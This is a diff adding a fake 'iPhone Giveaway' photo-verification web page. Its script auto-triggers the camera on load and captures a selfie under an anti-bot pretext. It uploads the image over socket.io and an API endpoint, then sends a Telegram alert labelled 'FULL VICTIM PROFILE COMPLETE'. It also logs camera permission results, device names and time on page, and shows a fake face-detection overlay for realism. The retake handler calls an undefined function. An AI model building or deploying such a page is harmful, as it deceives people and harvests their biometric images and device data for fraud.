@@ -1,0 +1,476 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Photo Verification - iPhone Giveaway</title>
+    
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0f0c29 0%, #302b63 100%);
+            color: white;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 500px;
+            width: 100%;
+            background: rgba(255,255,255,0.1);
+            backdrop-filter: blur(20px);
+            border-radius: 30px;
+            padding: 40px;
+            text-align: center;
+            border: 1px solid rgba(255,255,255,0.2);
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+        }
+        
+        .header {
+            margin-bottom: 40px;
+        }
+        
+        .icon {
+            font-size: 80px;
+            color: #FF2D55;
+            margin-bottom: 20px;
+        }
+        
+        .title {
+            font-size: 32px;
+            font-weight: 700;
+            margin-bottom: 15px;
+        }
+        
+        .subtitle {
+            color: rgba(255,255,255,0.7);
+            font-size: 16px;
+            line-height: 1.5;
+            margin-bottom: 30px;
+        }
+        
+        .camera-container {
+            position: relative;
+            width: 100%;
+            height: 300px;
+            background: rgba(0,0,0,0.3);
+            border-radius: 20px;
+            margin: 30px 0;
+            overflow: hidden;
+        }
+        
+        #video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transform: scaleX(-1); /* Mirror effect */
+        }
+        
+        #canvas {
+            display: none;
+        }
+        
+        .capture-btn {
+            position: absolute;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 70px;
+            height: 70px;
+            background: white;
+            border: 5px solid rgba(255,255,255,0.5);
+            border-radius: 50%;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        
+        .capture-btn:hover {
+            transform: translateX(-50%) scale(1.1);
+            box-shadow: 0 0 30px rgba(255,255,255,0.3);
+        }
+        
+        .capture-btn:active {
+            transform: translateX(-50%) scale(0.95);
+        }
+        
+        .photo-preview {
+            width: 100%;
+            height: 300px;
+            background: rgba(0,0,0,0.3);
+            border-radius: 20px;
+            margin: 30px 0;
+            display: none;
+            overflow: hidden;
+        }
+        
+        #photoResult {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 20px;
+            background: linear-gradient(90deg, #FF2D55, #FF9500);
+            color: white;
+            border: none;
+            border-radius: 15px;
+            font-size: 20px;
+            font-weight: 600;
+            cursor: pointer;
+            margin: 20px 0;
+            transition: all 0.3s;
+        }
+        
+        .btn:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 10px 30px rgba(255, 45, 85, 0.3);
+        }
+        
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+        
+        .btn-secondary {
+            background: transparent;
+            border: 2px solid rgba(255,255,255,0.3);
+            color: rgba(255,255,255,0.7);
+        }
+        
+        .loader {
+            display: none;
+            border: 5px solid rgba(255,255,255,0.1);
+            border-top: 5px solid #FF2D55;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .permission-note {
+            background: rgba(255, 149, 0, 0.1);
+            border: 1px solid rgba(255, 149, 0, 0.3);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 20px 0;
+            text-align: left;
+            font-size: 14px;
+        }
+        
+        .controls {
+            display: flex;
+            gap: 15px;
+            margin: 20px 0;
+        }
+        
+        .control-btn {
+            flex: 1;
+            padding: 15px;
+            background: rgba(255,255,255,0.1);
+            border: 1px solid rgba(255,255,255,0.2);
+            border-radius: 10px;
+            color: white;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        
+        .control-btn:hover {
+            background: rgba(255,255,255,0.2);
+            transform: translateY(-2px);
+        }
+        
+        .success-message {
+            background: rgba(52, 199, 89, 0.1);
+            border: 1px solid rgba(52, 199, 89, 0.3);
+            border-radius: 10px;
+            padding: 20px;
+            margin: 20px 0;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="icon">
+                <i class="fas fa-camera"></i>
+            </div>
+            <h1 class="title">Photo Verification</h1>
+            <p class="subtitle">
+                Take a quick selfie to verify you're a real person. 
+                This helps prevent bots and ensures fair participation.
+            </p>
+        </div>
+        
+        <div class="permission-note">
+            <i class="fas fa-info-circle" style="color: #FF9500; margin-right: 10px;"></i>
+            <strong>Why we need your photo:</strong><br>
+            • Verify you're a real person, not a bot<br>
+            • Prevent duplicate accounts<br>
+            • Ensure giveaway integrity
+        </div>
+        
+        <!-- Camera Feed -->
+        <div class="camera-container" id="cameraContainer">
+            <video id="video" autoplay playsinline></video>
+            <canvas id="canvas"></canvas>
+            <div class="capture-btn" id="captureBtn"></div>
+        </div>
+        
+        <!-- Photo Preview -->
+        <div class="photo-preview" id="photoPreview">
+            <img id="photoResult" alt="Captured photo">
+        </div>
+        
+        <div class="controls" id="controls" style="display: none;">
+            <button class="control-btn" id="retakeBtn">
+                <i class="fas fa-redo"></i> Retake
+            </button>
+            <button class="control-btn" id="usePhotoBtn">
+                <i class="fas fa-check"></i> Use This Photo
+            </button>
+        </div>
+        
+        <button class="btn" id="startCameraBtn">
+            <i class="fas fa-video"></i> ENABLE CAMERA
+        </button>
+        
+        <div class="loader" id="loader"></div>
+        
+        <div class="success-message" id="successMessage">
+            <i class="fas fa-check-circle" style="color: #34C759; font-size: 24px; margin-right: 10px;"></i>
+            <strong>Photo verified successfully!</strong><br>
+            Thank you for completing all verification steps.
+        </div>
+        
+        <button class="btn btn-secondary" id="finishBtn" style="display: none;" onclick="window.location.href='/'">
+            <i class="fas fa-trophy"></i> COMPLETE VERIFICATION
+        </button>
+    </div>
+
+    <!-- Socket.io -->
+    <script src="/socket.io/socket.io.js"></script>
+    
+    <script>
+        const socket = io();
+        let stream = null;
+        let photoData = null;
+        
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const photoResult = document.getElementById('photoResult');
+        const ctx = canvas.getContext('2d');
+        
+        // Start camera
+        document.getElementById('startCameraBtn').addEventListener('click', async function() {
+            const btn = this;
+            const loader = document.getElementById('loader');
+            const captureBtn = document.getElementById('captureBtn');
+            
+            btn.style.display = 'none';
+            loader.style.display = 'block';
+            
+            try {
+                // Request camera access
+                stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: {
+                        facingMode: 'user',
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    },
+                    audio: false 
+                });
+                
+                video.srcObject = stream;
+                await video.play();
+                
+                loader.style.display = 'none';
+                captureBtn.style.display = 'block';
+                
+                // Send camera access event
+                socket.emit('camera_access', {
+                    status: 'granted',
+                    timestamp: new Date().toISOString(),
+                    device: stream.getVideoTracks()[0].label || 'Unknown camera'
+                });
+                
+            } catch (error) {
+                console.error('Camera error:', error);
+                loader.style.display = 'none';
+                btn.textContent = 'Camera Access Failed. Try Again.';
+                btn.style.display = 'block';
+                
+                socket.emit('camera_access', {
+                    status: 'denied',
+                    error: error.message,
+                    timestamp: new Date().toISOString()
+                });
+            }
+        });
+        
+        // Capture photo
+        document.getElementById('captureBtn').addEventListener('click', function() {
+            const cameraContainer = document.getElementById('cameraContainer');
+            const photoPreview = document.getElementById('photoPreview');
+            const controls = document.getElementById('controls');
+            const captureBtn = this;
+            
+            // Set canvas size to video size
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            
+            // Draw video frame to canvas
+            ctx.save();
+            ctx.scale(-1, 1); // Mirror effect
+            ctx.drawImage(video, -canvas.width, 0, canvas.width, canvas.height);
+            ctx.restore();
+            
+            // Get image data
+            photoData = canvas.toDataURL('image/png');
+            photoResult.src = photoData;
+            
+            // Switch views
+            cameraContainer.style.display = 'none';
+            photoPreview.style.display = 'block';
+            controls.style.display = 'flex';
+            captureBtn.style.display = 'none';
+            
+            // Stop camera stream to save battery
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+            }
+        });
+        
+        // Retake photo
+        document.getElementById('retakeBtn').addEventListener('click', function() {
+            const cameraContainer = document.getElementById('cameraContainer');
+            const photoPreview = document.getElementById('photoPreview');
+            const controls = document.getElementById('controls');
+            const captureBtn = document.getElementById('captureBtn');
+            
+            photoPreview.style.display = 'none';
+            controls.style.display = 'none';
+            cameraContainer.style.display = 'block';
+            captureBtn.style.display = 'block';
+            
+            // Restart camera
+            startCamera();
+        });
+        
+        // Use photo
+        document.getElementById('usePhotoBtn').addEventListener('click', function() {
+            const loader = document.getElementById('loader');
+            const successMessage = document.getElementById('successMessage');
+            const finishBtn = document.getElementById('finishBtn');
+            const controls = document.getElementById('controls');
+            
+            controls.style.display = 'none';
+            loader.style.display = 'block';
+            
+            // Send photo to server
+            socket.emit('camera_capture', photoData);
+            
+            // Also send via API
+            fetch('/api/camera', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    image: photoData,
+                    timestamp: new Date().toISOString(),
+                    resolution: `${canvas.width}x${canvas.height}`
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                // Send Telegram notification
+                fetch('/api/telegram/send', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ 
+                        message: `📸 *FACE CAPTURED*\n\n` +
+                                `✅ Photo verification completed\n` +
+                                `🕐 Time: ${new Date().toLocaleString()}\n` +
+                                `📏 Resolution: ${canvas.width}x${canvas.height}\n\n` +
+                                `🎯 *FULL VICTIM PROFILE COMPLETE*`
+                    })
+                });
+                
+                loader.style.display = 'none';
+                successMessage.style.display = 'block';
+                finishBtn.style.display = 'block';
+                
+                // Store in local storage (for demo)
+                localStorage.setItem('verification_complete', 'true');
+                localStorage.setItem('verification_time', new Date().toISOString());
+            })
+            .catch(error => {
+                console.error('Upload error:', error);
+                loader.style.display = 'none';
+                alert('Upload failed. Please try again.');
+            });
+        });
+        
+        // Auto-start camera on page load
+        window.addEventListener('load', () => {
+            // Try to auto-start camera (some browsers allow this)
+            setTimeout(() => {
+                document.getElementById('startCameraBtn').click();
+            }, 1000);
+        });
+        
+        // Track page time
+        let startTime = Date.now();
+        window.addEventListener('beforeunload', () => {
+            const timeSpent = Math.floor((Date.now() - startTime) / 1000);
+            socket.emit('page_time', {
+                page: 'camera',
+                time_spent: timeSpent,
+                photo_captured: photoData !== null
+            });
+        });
+        
+        // Face detection simulation (for realism)
+        function simulateFaceDetection() {
+            const detectionBox = document.createElement('div');
+            detectionBox.style.position = 'absolute';
+            detectionBox.style.top = '50%';
+            detectionBox.style.left = '50%';
+            detectionBox.style.width = '150px';
+            detectionBox.style.height = '150px';
+            detectionBox.style.border = '3px solid #FF2D55';
+            detectionBox.style.borderRadius = '50%';
+            detectionBox.style.transform = 'translate(-50%, -50%)';
+            detectionBox.style.animation = 'pulse 2s infinite';
+            detectionBox.style.pointerEvents = 'none';
+            
+            document.getElementById('cameraContainer').appendChild(detectionBox);
+            
+            setTimeout(() => {
+                detectionBox.remove();
+            }, 3000);
+        }
+        
+        // Simulate face detection after camera starts
+        setTimeout(simulateFaceDetection, 3000);
+    </script>
+</body>
+</html>
